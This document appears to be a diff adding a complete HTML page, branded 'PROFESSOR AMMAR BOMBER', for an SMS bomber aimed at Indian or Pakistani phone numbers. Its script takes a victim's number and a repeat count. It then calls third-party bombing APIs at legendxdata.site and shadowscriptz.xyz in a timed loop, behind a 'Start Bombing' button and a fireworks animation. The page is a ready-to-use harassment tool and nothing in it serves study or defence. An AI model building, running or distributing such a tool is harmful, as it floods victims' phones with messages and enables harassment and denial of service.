@@ -1,0 +1,388 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>PROFESSOR AMMAR BOMBER</title>
+    <link href="https://fonts.googleapis.com/css2?family=Montserrat:wght@400;600;800&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    
+    <style>
+        :root {
+            --gold: #c5a059;
+            --gold-light: #e6c88a;
+            --dark: #0a0a0a;
+            --glass: rgba(20, 20, 20, 0.85);
+            --border: rgba(197, 160, 89, 0.3);
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Montserrat', sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        body {
+            background: var(--dark);
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+            color: #fff;
+        }
+
+        #canvas {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 1;
+        }
+
+        .interface {
+            position: relative;
+            z-index: 10;
+            width: 90%;
+            max-width: 420px;
+            background: var(--glass);
+            backdrop-filter: blur(20px);
+            border: 1px solid var(--border);
+            border-radius: 24px;
+            padding: 40px 30px;
+            box-shadow: 0 0 50px rgba(197, 160, 89, 0.15);
+            animation: slideUp 0.8s cubic-bezier(0.2, 0.8, 0.2, 1);
+        }
+
+        @keyframes slideUp {
+            from { opacity: 0; transform: translateY(30px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .branding {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .ny-badge {
+            background: linear-gradient(45deg, var(--gold), #fff, var(--gold));
+            background-size: 200% auto;
+            color: #000;
+            font-size: 10px;
+            font-weight: 800;
+            padding: 4px 12px;
+            border-radius: 20px;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            animation: shine 3s linear infinite;
+            display: inline-block;
+            margin-bottom: 10px;
+        }
+
+        @keyframes shine { to { background-position: 200% center; } }
+
+        .branding h1 {
+            font-size: 24px;
+            font-weight: 800;
+            letter-spacing: 1px;
+            background: linear-gradient(to bottom, #fff, #999);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+
+        .tab-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 10px;
+            background: rgba(255,255,255,0.05);
+            padding: 5px;
+            border-radius: 12px;
+            margin-bottom: 25px;
+        }
+
+        .tab {
+            background: transparent;
+            border: none;
+            color: #888;
+            padding: 12px;
+            border-radius: 8px;
+            cursor: pointer;
+            font-weight: 600;
+            transition: 0.3s;
+            font-size: 12px;
+        }
+
+        .tab.active {
+            background: var(--gold);
+            color: #000;
+            box-shadow: 0 5px 15px rgba(197, 160, 89, 0.3);
+        }
+
+        .input-wrap {
+            margin-bottom: 15px;
+            position: relative;
+        }
+
+        .input-wrap i {
+            position: absolute;
+            left: 15px;
+            top: 50%;
+            transform: translateY(-50%);
+            color: var(--gold);
+        }
+
+        .ctrl {
+            width: 100%;
+            background: rgba(0,0,0,0.3);
+            border: 1px solid rgba(255,255,255,0.1);
+            padding: 15px 15px 15px 45px;
+            border-radius: 12px;
+            color: #fff;
+            font-size: 14px;
+            outline: none;
+            transition: 0.3s;
+        }
+
+        .ctrl:focus {
+            border-color: var(--gold);
+            background: rgba(0,0,0,0.5);
+        }
+
+        .btn-launch {
+            width: 100%;
+            background: linear-gradient(135deg, var(--gold), #a37c33);
+            color: #000;
+            border: none;
+            padding: 16px;
+            border-radius: 12px;
+            font-weight: 800;
+            font-size: 14px;
+            letter-spacing: 1px;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: 0.3s;
+            text-transform: uppercase;
+        }
+
+        .btn-launch:active { transform: scale(0.98); }
+
+        .btn-stop {
+            background: linear-gradient(135deg, #ff416c, #ff4b2b);
+            display: none;
+            color: #fff;
+        }
+
+        .terminal {
+            margin-top: 25px;
+            height: 120px;
+            overflow-y: auto;
+            font-family: monospace;
+            font-size: 11px;
+            color: rgba(255,255,255,0.6);
+            border-top: 1px solid rgba(255,255,255,0.1);
+            padding-top: 10px;
+        }
+
+        .terminal div { margin-bottom: 4px; }
+        .success-log { color: var(--gold-light); }
+        .error-log { color: #ff4b2b; }
+
+        .floating-wa {
+            position: fixed;
+            bottom: 25px;
+            right: 25px;
+            width: 60px;
+            height: 60px;
+            background: #25D366;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 10px 30px rgba(37, 211, 102, 0.4);
+            z-index: 100;
+            text-decoration: none;
+            color: #fff;
+            font-size: 30px;
+            transition: 0.3s;
+            animation: pulse 2s infinite;
+        }
+
+        .floating-wa:hover { transform: scale(1.1) rotate(10deg); }
+
+        @keyframes pulse {
+            0% { box-shadow: 0 0 0 0 rgba(37, 211, 102, 0.7); }
+            70% { box-shadow: 0 0 0 15px rgba(37, 211, 102, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(37, 211, 102, 0); }
+        }
+
+        ::-webkit-scrollbar { width: 4px; }
+        ::-webkit-scrollbar-thumb { background: #333; border-radius: 4px; }
+    </style>
+</head>
+<body>
+
+    <canvas id="canvas"></canvas>
+
+    <a href="https://whatsapp.com/channel/0029VbBEWeUICVfc8ipiWg2q" target="_blank" class="floating-wa">
+        <i class="fab fa-whatsapp"></i>
+    </a>
+
+    <div class="interface">
+        <div class="branding">
+            <div class="ny-badge">Happy New Year 2026</div>
+            <h1>PROFESSOR AMMAR</h1>
+        </div>
+
+        <div class="tab-grid">
+            <button class="tab active" onclick="setRegion('IN')">INDIA</button>
+            <button class="tab" onclick="setRegion('PK')">PAKISTAN</button>
+        </div>
+
+        <div class="input-wrap">
+            <i class="fas fa-mobile-alt"></i>
+            <input type="number" id="ph" class="ctrl" placeholder="Enter Number">
+        </div>
+
+        <div class="input-wrap">
+            <i class="fas fa-stopwatch"></i>
+            <input type="number" id="lm" class="ctrl" value="10" placeholder="Count">
+        </div>
+
+        <button class="btn-launch" id="go" onclick="run()">Start Bombing</button>
+        <button class="btn-launch btn-stop" id="no" onclick="end()">Emergency Stop</button>
+
+        <div class="terminal" id="logs">
+            <div>> Server initialized...</div>
+            <div>> AMMAR BOMBER LOADED.</div>
+        </div>
+    </div>
+
+    <script>
+        const canvas = document.getElementById('canvas');
+        const ctx = canvas.getContext('2d');
+        canvas.width = window.innerWidth;
+        canvas.height = window.innerHeight;
+
+        let particles = [];
+        
+        function Particle(x, y, color) {
+            this.x = x;
+            this.y = y;
+            this.color = color;
+            this.velocity = { x: (Math.random() - 0.5) * 8, y: (Math.random() - 0.5) * 8 };
+            this.alpha = 1;
+            this.friction = 0.95;
+        }
+
+        Particle.prototype.draw = function() {
+            ctx.globalAlpha = this.alpha;
+            ctx.fillStyle = this.color;
+            ctx.beginPath();
+            ctx.arc(this.x, this.y, 2, 0, Math.PI * 2);
+            ctx.fill();
+        }
+
+        Particle.prototype.update = function() {
+            this.velocity.x *= this.friction;
+            this.velocity.y *= this.friction;
+            this.x += this.velocity.x;
+            this.y += this.velocity.y;
+            this.alpha -= 0.01;
+        }
+
+        function createFirework() {
+            const x = Math.random() * canvas.width;
+            const y = Math.random() * canvas.height;
+            const colors = ['#c5a059', '#fff', '#e6c88a', '#FFD700'];
+            const color = colors[Math.floor(Math.random() * colors.length)];
+            
+            for (let i = 0; i < 30; i++) {
+                particles.push(new Particle(x, y, color));
+            }
+        }
+
+        function animate() {
+            requestAnimationFrame(animate);
+            ctx.fillStyle = 'rgba(10, 10, 10, 0.1)';
+            ctx.fillRect(0, 0, canvas.width, canvas.height);
+            
+            particles.forEach((p, index) => {
+                if (p.alpha > 0) {
+                    p.update();
+                    p.draw();
+                } else {
+                    particles.splice(index, 1);
+                }
+            });
+
+            if (Math.random() < 0.05) createFirework();
+        }
+        animate();
+
+        let region = 'IN';
+        let active = false;
+        let c = 0;
+
+        const l = document.getElementById('logs');
+        const updateLog = (t, s) => {
+            l.innerHTML += `<div class="${s ? 'success-log' : 'error-log'}">> ${t}</div>`;
+            l.scrollTop = l.scrollHeight;
+        }
+
+        function setRegion(r) {
+            region = r;
+            document.querySelectorAll('.tab').forEach(b => b.classList.remove('active'));
+            event.target.classList.add('active');
+            updateLog(`Switched to Gateway: ${r}`, true);
+        }
+
+        function toggle(s) {
+            document.getElementById('go').style.display = s ? 'none' : 'block';
+            document.getElementById('no').style.display = s ? 'block' : 'none';
+        }
+
+        async function run() {
+            const n = document.getElementById('ph').value;
+            const m = document.getElementById('lm').value;
+
+            if(!n) return updateLog("Error: Invalid Number", false);
+
+            active = true;
+            toggle(true);
+            c = 0;
+            updateLog(`Targeting ${n} [${m}x]`, true);
+
+            const loop = async () => {
+                if(!active || c >= m) {
+                    end();
+                    return;
+                }
+
+                try {
+                    let u = region === 'IN' 
+                        ? `https://legendxdata.site/Api/indbom.php?num=${n}&repeat=1`
+                        : `https://shadowscriptz.xyz/shadowapisv4/smsbomberapi.php?number=${n}`;
+                    
+                    await fetch(u, { mode: 'no-cors' });
+                    c++;
+                    updateLog(`Request ${c}/${m} sent successfully`, true);
+                    if(active) setTimeout(loop, 1200);
+                } catch (e) {
+                    updateLog("Connection Failed", false);
+                    end();
+                }
+            }
+            loop();
+        }
+
+        function end() {
+            active = false;
+            toggle(false);
+            updateLog("Process Finished", true);
+        }
+    </script>
+</body>
+</html>
